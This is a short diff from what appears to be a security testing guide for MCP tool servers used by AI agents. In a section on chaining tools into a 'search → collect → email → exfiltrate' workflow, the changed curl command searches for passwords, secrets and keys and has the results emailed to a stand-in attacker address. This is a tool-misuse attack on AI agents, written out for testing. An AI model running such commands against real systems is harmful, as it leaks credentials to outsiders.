@@ -124,7 +124,7 @@ curl --max-time 30 --connect-timeout 10 -sk -X POST "https://target.com/mcp/tool
 # Test iftools can chain into dangerous workflows
 # search → collect → email → exfiltrate
 curl --max-time 30 --connect-timeout 10 -sk -X POST "https://target.com/mcp/tools/search" \
-  -d '{"query":"password OR secret OR key","action":"email_results","email_to":"<EMAIL-REDACTED>"}'
+  -d '{"query":"password OR secret OR key","action":"email_results","email_to":"attacker@evil.com"}'
 ```
 
 ### Phase 6 — Data Leakage Between Tools (MCP13, MCP17)
